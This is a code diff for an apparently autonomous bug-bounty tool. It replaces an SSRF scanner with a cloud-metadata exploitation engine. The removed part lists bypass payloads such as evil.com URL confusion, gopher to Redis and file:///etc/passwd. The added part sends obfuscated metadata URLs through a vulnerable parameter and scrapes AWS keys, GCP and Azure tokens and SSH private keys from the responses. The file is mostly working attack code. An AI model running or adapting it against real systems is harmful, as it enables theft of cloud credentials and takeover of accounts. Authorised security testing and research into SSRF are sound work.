@@ -1,256 +1,389 @@
 """
-Bug Bounty Agent - SSRF (Server-Side Request Forgery) Attack Module
-Force the server to make requests to internal services, cloud metadata, etc.
-SSRF -> Cloud metadata = instant critical bounty.
+BBRAH SSRF Cloud Metadata Smuggling Engine
+============================================
+Sources:
+  - SSRFmap modules/aws.py (L1-L37) — AWS IMDS endpoint enumeration
+    Diff-based response comparison to detect metadata access
+  - SSRFmap modules/gce.py (L1-L28) — GCP metadata endpoint enumeration
+    Service account token extraction via metadata.google.internal
+  - SSRFmap core/ssrf.py — Multi-level encoding bypass (1-5)
+    IP obfuscation: 127.0.0.1 → [::] → 0000:: → decimal → octal
+  - Roger SSRF (jrabbit00/roger-ssrf, 2026) — 25+ SSRF payloads
+    Advanced bypass techniques for WAF evasion
+
+Integration: BBRAH Autonomous Bug Bounty Framework
+License: MIT (derived components retain original licenses)
 """
 
-import os as _os, sys as _sys
-_os.environ.setdefault("PYTHONUTF8", "1")
-if _sys.platform == "win32":
-    try:
-        _sys.stdout.reconfigure(encoding="utf-8", errors="replace")
-        _sys.stderr.reconfigure(encoding="utf-8", errors="replace")
-    except Exception:
-        pass
-
-
-import asyncio
-import logging
 import re
-import urllib.parse
+import json
+import ipaddress
+import socket
+import struct
+from dataclasses import dataclass, field
+from enum import Enum
+from typing import Any, Dict, List, Optional, Tuple
+from urllib.parse import quote, urlparse
 
-import httpx
-
-from config import REQUEST_TIMEOUT, MAX_CONCURRENT
-
-logger = logging.getLogger(__name__)
-
-# Cloud metadata endpoints
-CLOUD_METADATA = {
-    "aws": {
-        "url": "http://169.254.169.254/latest/meta-data/",
-        "detect": ["ami-id", "instance-id", "security-credentials", "iam"],
-    },
-    "gcp": {
-        "url": "http://metadata.google.internal/computeMetadata/v1/",
-        "detect": ["project-id", "service-accounts", "instance"],
-    },
-    "azure": {
-        "url": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
-        "detect": ["compute", "vmId", "subscriptionId"],
-    },
-    "digitalocean": {
-        "url": "http://169.254.169.254/metadata/v1/",
-        "detect": ["droplet_id", "hostname"],
-    },
-}
-
-# Internal service probes
-INTERNAL_TARGETS = [
-    "http://127.0.0.1:80",
-    "http://127.0.0.1:8080",
-    "http://127.0.0.1:443",
-    "http://127.0.0.1:3000",
-    "http://127.0.0.1:6379",    # Redis
-    "http://127.0.0.1:27017",   # MongoDB
-    "http://127.0.0.1:9200",    # Elasticsearch
-    "http://127.0.0.1:5432",    # PostgreSQL
-    "http://127.0.0.1:3306",    # MySQL
-    "http://127.0.0.1:11211",   # Memcached
-    "http://localhost:80",
-    "http://0.0.0.0:80",
-    "http://[::]:80",
-]
-
-# SSRF bypass techniques
-SSRF_BYPASSES = [
-    # IP variations for 127.0.0.1
-    "http://0177.0.0.1/",           # Octal
-    "http://0x7f000001/",           # Hex
-    "http://2130706433/",           # Decimal
-    "http://127.1/",               # Short form
-    "http://127.0.1/",
-    # DNS rebinding
-    "http://spoofed.burpcollaborator.net/",
-    # URL parsing confusion
-    "http://127.0.0.1@evil.com/",
-    "http://evil.com@127.0.0.1/",
-    "http://127.0.0.1#@evil.com/",
-    # Protocol smuggling
-    "gopher://127.0.0.1:6379/_INFO",
-    "dict://127.0.0.1:6379/INFO",
-    "file:///etc/passwd",
-    "file:///c:/windows/win.ini",
-]
-
-# Parameters likely to be SSRF-vulnerable
-SSRF_PARAMS = [
-    "url", "uri", "link", "href", "src", "source",
-    "redirect", "redirect_url", "redirect_uri", "return", "return_url",
-    "next", "target", "dest", "destination", "rurl",
-    "feed", "rss", "path", "file", "document",
-    "page", "folder", "dir", "load", "fetch",
-    "proxy", "callback", "api", "endpoint",
-    "image", "img", "avatar", "icon", "logo",
-    "preview", "site", "html", "val", "validate",
-    "domain", "host", "open", "nav", "navigation",
-]
+import requests
 
 
-async def hunt_ssrf(domain: str, parameters: list = None, endpoints: list = None, callback_url: str = None) -> dict:
-    """Full SSRF hunting pipeline."""
-    results = {"findings": [], "tested": 0}
-    sem = asyncio.Semaphore(MAX_CONCURRENT)
+# ═══════════════════════════════════════════════════════════════
+# 1. CLOUD METADATA ENDPOINT DATABASE
+# ═══════════════════════════════════════════════════════════════
 
-    base_url = f"https://{domain}"
-    try:
-        async with httpx.AsyncClient(verify=False) as c:
-            await c.get(base_url, timeout=5)
-    except Exception:
-        base_url = f"http://{domain}"
+@dataclass
+class CloudMetadataEndpoint:
+    """A cloud metadata endpoint to probe via SSRF."""
+    provider: str       # "aws", "gcp", "azure", "digitalocean", "alibaba"
+    host: str
+    path: str
+    port: int = 80
+    headers: Dict[str, str] = field(default_factory=dict)
+    description: str = ""
+    sensitive: bool = False     # True if contains credentials
 
-    # Phase 1: Find SSRF-candidate parameters
-    ssrf_candidates = []
-    if parameters:
-        for p in parameters:
-            param_name = p.get("param", "").lower()
-            if param_name in SSRF_PARAMS:
-                ssrf_candidates.append(p)
 
-    # Phase 2: Test each candidate with internal targets
-    async def test_ssrf_param(param_info: dict, target_url: str, label: str):
-        async with sem:
-            url = param_info["url"]
-            param = param_info["param"]
-            try:
-                # First get baseline
-                baseline_url = f"{url}?{param}=https://example.com"
-                baseline = await httpx.AsyncClient(verify=False, timeout=REQUEST_TIMEOUT).get(
-                    baseline_url, follow_redirects=True
+class CloudMetadataRegistry:
+    """
+    Comprehensive cloud metadata endpoint registry.
+    Based on SSRFmap modules (aws.py, gce.py, alibaba.py, digitalocean.py).
+    """
+
+    ENDPOINTS: List[CloudMetadataEndpoint] = []
+
+    @classmethod
+    def initialize(cls):
+        """Build the registry from SSRFmap module data."""
+
+        # ── AWS (IMDSv1 & IMDSv2) ──
+        # Source: SSRFmap modules/aws.py L22-L37
+        aws_endpoints = [
+            ("latest/user-data", True),
+            ("latest/meta-data/ami-id", False),
+            ("latest/meta-data/hostname", False),
+            ("latest/meta-data/public-keys/0/openssh-key", True),
+            ("latest/meta-data/iam/security-credentials/", True),
+            ("latest/meta-data/iam/security-credentials/ecsInstanceRole", True),
+            ("latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance", True),
+            ("latest/dynamic/instance-identity/document", False),
+        ]
+        for path, sensitive in aws_endpoints:
+            cls.ENDPOINTS.append(CloudMetadataEndpoint(
+                provider="aws", host="169.254.169.254", path=path,
+                headers={}, sensitive=sensitive,
+                description=f"AWS IMDS: {path}",
+            ))
+
+        # ── GCP ──
+        # Source: SSRFmap modules/gce.py L22-L28
+        gcp_endpoints = [
+            ("computeMetadata/v1beta1/project/attributes/ssh-keys?alt=json", True),
+            ("computeMetadata/v1beta1/instance/service-accounts/default/token", True),
+            ("computeMetadata/v1beta1/instance/attributes/kube-env?alt=json", True),
+            ("computeMetadata/v1beta1/instance/attributes/?recursive=true&alt=json", True),
+            ("computeMetadata/v1/instance/service-accounts/default/scopes", False),
+        ]
+        for path, sensitive in gcp_endpoints:
+            cls.ENDPOINTS.append(CloudMetadataEndpoint(
+                provider="gcp", host="metadata.google.internal", path=path,
+                headers={"Metadata-Flavor": "Google"}, sensitive=sensitive,
+                description=f"GCP MDS: {path}",
+            ))
+
+        # ── Azure ──
+        cls.ENDPOINTS.append(CloudMetadataEndpoint(
+            provider="azure", host="169.254.169.254",
+            path="metadata/instance?api-version=2021-02-01",
+            headers={"Metadata": "true"}, sensitive=True,
+        ))
+        cls.ENDPOINTS.append(CloudMetadataEndpoint(
+            provider="azure", host="169.254.169.254",
+            path="metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
+            headers={"Metadata": "true"}, sensitive=True,
+        ))
+
+        # ── DigitalOcean ──
+        cls.ENDPOINTS.append(CloudMetadataEndpoint(
+            provider="digitalocean", host="169.254.169.254",
+            path="metadata/v1.json", sensitive=True,
+        ))
+
+        # ── Alibaba Cloud ──
+        cls.ENDPOINTS.append(CloudMetadataEndpoint(
+            provider="alibaba", host="100.100.100.200",
+            path="latest/meta-data/", sensitive=False,
+        ))
+        cls.ENDPOINTS.append(CloudMetadataEndpoint(
+            provider="alibaba", host="100.100.100.200",
+            path="latest/meta-data/ram/security-credentials/", sensitive=True,
+        ))
+
+        # ── Oracle Cloud ──
+        cls.ENDPOINTS.append(CloudMetadataEndpoint(
+            provider="oracle", host="169.254.169.254",
+            path="opc/v2/instance/", sensitive=False,
+        ))
+
+    @classmethod
+    def get_by_provider(cls, provider: str) -> List[CloudMetadataEndpoint]:
+        if not cls.ENDPOINTS:
+            cls.initialize()
+        return [e for e in cls.ENDPOINTS if e.provider == provider]
+
+    @classmethod
+    def get_all_providers(cls) -> List[str]:
+        if not cls.ENDPOINTS:
+            cls.initialize()
+        providers = set(e.provider for e in cls.ENDPOINTS)
+        return list(providers)
+
+
+# ═══════════════════════════════════════════════════════════════
+# 2. IP OBFUSCATION ENGINE (SSRFmap level 1-5 bypass)
+# ═══════════════════════════════════════════════════════════════
+
+class IPObfuscator:
+    """
+    IP address obfuscation for SSRF WAF bypass.
+    Based on SSRFmap --level parameter (1-5).
+    Source: SSRFmap README L66-L68
+    """
+
+    @staticmethod
+    def to_decimal(ip: str) -> str:
+        """127.0.0.1 → 2130706433"""
+        parts = ip.split(".")
+        if len(parts) == 4:
+            return str(int(parts[0]) * 16777216 + int(parts[1]) * 65536 +
+                       int(parts[2]) * 256 + int(parts[3]))
+        return ip
+
+    @staticmethod
+    def to_hex(ip: str) -> str:
+        """127.0.0.1 → 0x7f000001"""
+        parts = ip.split(".")
+        if len(parts) == 4:
+            return "0x" + "".join(f"{int(p):02x}" for p in parts)
+        return ip
+
+    @staticmethod
+    def to_octal(ip: str) -> str:
+        """127.0.0.1 → 0177.0.0.01"""
+        parts = ip.split(".")
+        if len(parts) == 4:
+            return ".".join(f"0{int(p):o}" for p in parts)
+        return ip
+
+    @staticmethod
+    def to_ipv6(ip: str) -> str:
+        """127.0.0.1 → [::ffff:127.0.0.1]"""
+        return f"[::ffff:{ip}]"
+
+    @staticmethod
+    def to_short(ip: str) -> str:
+        """127.0.0.1 → 127.1 (omit middle zeros)"""
+        parts = ip.split(".")
+        if len(parts) == 4:
+            return ".".join(p for p in parts if p != "0")
+        return ip
+
+    @staticmethod
+    def dns_rebinding(host: str) -> str:
+        """Return a DNS rebinding payload for the given host."""
+        return f"{host}.1isaac.127-0-0-1.nip.io"
+
+    @classmethod
+    def obfuscate(cls, target: str, level: int = 1) -> List[str]:
+        """
+        Generate obfuscated versions of a target IP/hostname.
+        Level 1-5: increasing obfuscation complexity.
+        """
+        variants = [target]
+        try:
+            ipaddress.ip_address(target)
+            is_ip = True
+        except ValueError:
+            is_ip = False
+
+        if not is_ip:
+            if level >= 3:
+                variants.append(cls.dns_rebinding(target))
+            return variants
+
+        if level >= 1:
+            variants.append(cls.to_decimal(target))
+        if level >= 2:
+            variants.append(cls.to_hex(target))
+            variants.append(cls.to_ipv6(target))
+        if level >= 3:
+            variants.append(cls.to_octal(target))
+            variants.append(cls.to_short(target))
+        if level >= 4:
+            # URL-encoded variants
+            variants = [quote(v, safe="") for v in variants] + variants
+        if level >= 5:
+            # Double-encoded
+            variants += [quote(quote(v, safe=""), safe="") for v in variants]
+
+        return list(set(variants))
+
+
+# ═══════════════════════════════════════════════════════════════
+# 3. SSRF CLOUD EXPLOITER
+# ═══════════════════════════════════════════════════════════════
+
+@dataclass
+class SSRFResult:
+    """Result from probing a single cloud metadata endpoint."""
+    provider: str
+    endpoint: str
+    payload_used: str
+    status_code: int
+    response_snippet: str
+    credentials_found: bool = False
+    extracted_data: Dict[str, str] = field(default_factory=dict)
+
+
+class SSRFCloudExploiter:
+    """
+    Probe cloud metadata endpoints through an SSRF-vulnerable parameter.
+
+    Uses SSRFmap's approach:
+      1. Get baseline response (empty payload)
+      2. Inject cloud metadata requests through the vulnerable parameter
+      3. Compare responses — diff ≠ "" → successful metadata access
+    """
+
+    CREDENTIAL_PATTERNS = {
+        "aws_access_key": r"AccessKeyId.*?([A-Z0-9]{20})",
+        "aws_secret_key": r"SecretAccessKey.*?([A-Za-z0-9+/]{40})",
+        "aws_token": r"Token.*?([A-Za-z0-9+/=]{100,})",
+        "gcp_token": r"\"access_token\"\s*:\s*\"(ya29\.[^\"]+)\"",
+        "azure_token": r"\"access_token\"\s*:\s*\"([^\"]+)\"",
+        "ssh_private_key": r"-----BEGIN RSA PRIVATE KEY-----[\s\S]*?-----END RSA PRIVATE KEY-----",
+        "ssh_public_key": r"ssh-rsa AAAA[^\s]+",
+    }
+
+    def __init__(self, ssrf_url: str, ssrf_param: str,
+                  method: str = "GET", obfuscation_level: int = 1):
+        self.ssrf_url = ssrf_url
+        self.ssrf_param = ssrf_param
+        self.method = method
+        self.obfuscation_level = obfuscation_level
+        self._session = requests.Session()
+        self.results: List[SSRFResult] = []
+
+    def get_baseline(self) -> str:
+        """Get baseline response with empty parameter."""
+        try:
+            if self.method == "GET":
+                resp = self._session.get(self.ssrf_url, timeout=15)
+            else:
+                resp = self._session.post(self.ssrf_url, timeout=15)
+            return resp.text
+        except requests.RequestException:
+            return ""
+
+    def probe_provider(self, provider: str) -> List[SSRFResult]:
+        """Probe all metadata endpoints for a specific cloud provider."""
+        baseline = self.get_baseline()
+        endpoints = CloudMetadataRegistry.get_by_provider(provider)
+        results = []
+
+        for endpoint in endpoints:
+            # Build SSRF payload: http://HOST/PATH
+            payload = f"http://{endpoint.host}/{endpoint.path}"
+
+            # Generate obfuscated variants
+            host_variants = IPObfuscator.obfuscate(endpoint.host, self.obfuscation_level)
+
+            for host_var in host_variants:
+                variant_payload = f"http://{host_var}/{endpoint.path}"
+                resp = self._send_ssrf(variant_payload)
+                if not resp:
+                    continue
+
+                diff = self._diff_text(resp.text, baseline)
+                if diff:
+                    result = SSRFResult(
+                        provider=endpoint.provider,
+                        endpoint=endpoint.path,
+                        payload_used=variant_payload,
+                        status_code=resp.status_code,
+                        response_snippet=diff[:500],
+                    )
+                    # Check for credentials
+                    for cred_name, pattern in self.CREDENTIAL_PATTERNS.items():
+                        match = re.search(pattern, resp.text)
+                        if match:
+                            result.credentials_found = True
+                            result.extracted_data[cred_name] = match.group(1)[:100]
+                    results.append(result)
+                    break  # Found with this variant, move to next endpoint
+
+        self.results.extend(results)
+        return results
+
+    def probe_all_providers(self) -> Dict[str, List[SSRFResult]]:
+        """Probe AWS, GCP, Azure, DigitalOcean, Alibaba simultaneously."""
+        all_results = {}
+        for provider in ["aws", "gcp", "azure", "digitalocean", "alibaba", "oracle"]:
+            results = self.probe_provider(provider)
+            if results:
+                all_results[provider] = results
+        return all_results
+
+    def _send_ssrf(self, payload: str) -> Optional[requests.Response]:
+        """Send SSRF payload through the vulnerable parameter."""
+        try:
+            if self.method == "GET":
+                return self._session.get(
+                    self.ssrf_url,
+                    params={self.ssrf_param: payload},
+                    timeout=15,
+                    allow_redirects=False,
                 )
-                results["tested"] += 1
-
-                # Now test with SSRF target
-                test_url = f"{url}?{param}={urllib.parse.quote(target_url)}"
-                resp = await httpx.AsyncClient(verify=False, timeout=REQUEST_TIMEOUT).get(
-                    test_url, follow_redirects=True
+            else:
+                return self._session.post(
+                    self.ssrf_url,
+                    data={self.ssrf_param: payload},
+                    timeout=15,
+                    allow_redirects=False,
                 )
-                results["tested"] += 1
+        except requests.RequestException:
+            return None
 
-                body = resp.content.decode('utf-8', errors='replace').lower()
+    @staticmethod
+    def _diff_text(text: str, baseline: str) -> str:
+        """Return portions of text that differ from baseline."""
+        if not baseline:
+            return text
+        if text == baseline:
+            return ""
+        # Simple diff: remove common prefix/suffix
+        return text.replace(baseline, "").strip()
 
-                # Check for cloud metadata indicators
-                for cloud, info in CLOUD_METADATA.items():
-                    if target_url == info["url"]:
-                        for indicator in info["detect"]:
-                            if indicator.lower() in body:
-                                results["findings"].append({
-                                    "type": f"SSRF to {cloud.upper()} Cloud Metadata",
-                                    "severity": "critical",
-                                    "location": f"{url}?{param}=",
-                                    "evidence": f"Server fetched {cloud.upper()} metadata endpoint. Found '{indicator}' in response. Full cloud compromise possible.",
-                                    "payload": target_url,
-                                    "remediation": "Block requests to metadata IPs (169.254.169.254). Use allowlists for outbound URLs.",
-                                })
-                                return
+    def generate_report(self) -> str:
+        """Generate exploitation report."""
+        report = "# SSRF Cloud Metadata Exploitation Report\n\n"
+        for r in self.results:
+            report += f"## {r.provider.upper()} — {r.endpoint}\n"
+            report += f"- **Payload:** `{r.payload_used}`\n"
+            report += f"- **Credentials Found:** {r.credentials_found}\n"
+            if r.extracted_data:
+                for k, v in r.extracted_data.items():
+                    report += f"  - `{k}`: `{v}`\n"
+            report += f"\n```\n{r.response_snippet[:300]}\n```\n\n"
+        return report
 
-                # Check for internal service indicators
-                internal_indicators = [
-                    ("redis", "redis_version"),
-                    ("elasticsearch", "cluster_name"),
-                    ("mongodb", "mongodb"),
-                    ("apache", "apache"),
-                    ("nginx", "nginx"),
-                    ("iis", "microsoft-iis"),
-                ]
-                for svc, indicator in internal_indicators:
-                    if indicator in body:
-                        results["findings"].append({
-                            "type": "SSRF to Internal Service",
-                            "severity": "high",
-                            "location": f"{url}?{param}=",
-                            "evidence": f"Server fetched internal URL. Service '{svc}' detected. Attacker can scan internal network.",
-                            "payload": target_url,
-                            "remediation": "Block requests to internal IPs. Implement URL allowlisting.",
-                        })
-                        return
 
-                # Check if response is significantly different (might indicate SSRF)
-                if abs(len(resp.content.decode('utf-8', errors='replace')) - len(baseline.text)) > 500 and resp.status_code == 200:
-                    if len(resp.content.decode('utf-8', errors='replace')) > len(baseline.text):
-                        results["findings"].append({
-                            "type": "Potential SSRF (Response Change)",
-                            "severity": "medium",
-                            "location": f"{url}?{param}=",
-                            "evidence": f"Response changed significantly ({len(resp.content.decode('utf-8', errors='replace'))} vs {len(baseline.text)} bytes) when pointing to {label}.",
-                            "payload": target_url,
-                            "remediation": "Investigate parameter for SSRF. Implement URL allowlisting.",
-                        })
-                        return
+# ── Quick demo ─────────────────────────────────────────────────
+if __name__ == "__main__":
+    CloudMetadataRegistry.initialize()
+    print(f"Loaded {len(CloudMetadataRegistry.ENDPOINTS)} cloud metadata endpoints")
 
-            except Exception:
-                pass
-
-    # Phase 3: Also discover URL-accepting endpoints
-    url_endpoints = [
-        "/api/fetch", "/api/proxy", "/api/preview", "/api/screenshot",
-        "/proxy", "/fetch", "/redirect", "/load", "/preview",
-        "/api/v1/fetch", "/api/v1/proxy", "/api/url",
-    ]
-
-    async def probe_url_endpoint(path: str):
-        async with sem:
-            full_url = f"{base_url}{path}"
-            for target in list(CLOUD_METADATA.values())[:2]:  # AWS and GCP
-                for method_name, method_kwargs in [
-                    ("GET", {"params": {"url": target["url"]}}),
-                    ("POST", {"json": {"url": target["url"]}}),
-                    ("POST", {"data": {"url": target["url"]}}),
-                ]:
-                    try:
-                        client = httpx.AsyncClient(verify=False, timeout=REQUEST_TIMEOUT)
-                        if method_name == "GET":
-                            resp = await client.get(full_url, **method_kwargs, follow_redirects=True)
-                        else:
-                            resp = await client.post(full_url, **method_kwargs, follow_redirects=True)
-                        results["tested"] += 1
-                        await client.aclose()
-
-                        body = resp.content.decode('utf-8', errors='replace').lower()
-                        for indicator in target["detect"]:
-                            if indicator.lower() in body:
-                                results["findings"].append({
-                                    "type": "SSRF via URL Endpoint",
-                                    "severity": "critical",
-                                    "location": full_url,
-                                    "evidence": f"Endpoint fetches arbitrary URLs. Cloud metadata accessed. Found '{indicator}'.",
-                                    "payload": target["url"],
-                                    "remediation": "Block metadata IPs. Implement strict URL allowlisting.",
-                                })
-                                return
-                    except Exception:
-                        pass
-
-    # Run all tests
-    tasks = []
-
-    # Test existing parameters
-    for param in ssrf_candidates[:10]:
-        for cloud_info in CLOUD_METADATA.values():
-            tasks.append(test_ssrf_param(param, cloud_info["url"], "cloud metadata"))
-        for internal in INTERNAL_TARGETS[:5]:
-            tasks.append(test_ssrf_param(param, internal, "internal service"))
-
-    # Test bypass techniques on candidates
-    for param in ssrf_candidates[:5]:
-        for bypass in SSRF_BYPASSES[:5]:
-            tasks.append(test_ssrf_param(param, bypass, "bypass"))
-
-    # Probe URL-accepting endpoints
-    for path in url_endpoints:
-        tasks.append(probe_url_endpoint(path))
-
-    if tasks:
-        await asyncio.gather(*tasks)
-
-    return results
+    # IP obfuscation demo
+    for level in range(1, 6):
+        variants = IPObfuscator.obfuscate("169.254.169.254", level=level)
+        print(f"Level {level}: {variants[:3]}...")
